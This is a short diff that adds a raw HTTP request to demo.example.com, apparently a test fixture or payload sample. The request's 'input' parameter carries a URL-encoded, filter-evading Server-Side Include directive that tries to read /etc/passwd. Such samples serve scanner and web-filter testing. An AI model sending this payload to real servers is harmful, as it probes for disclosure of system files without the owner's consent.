@@ -1,0 +1,4 @@
+GET /a?input=<!--%23/*x*/fsize%20file%3D"/etc/passwd"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
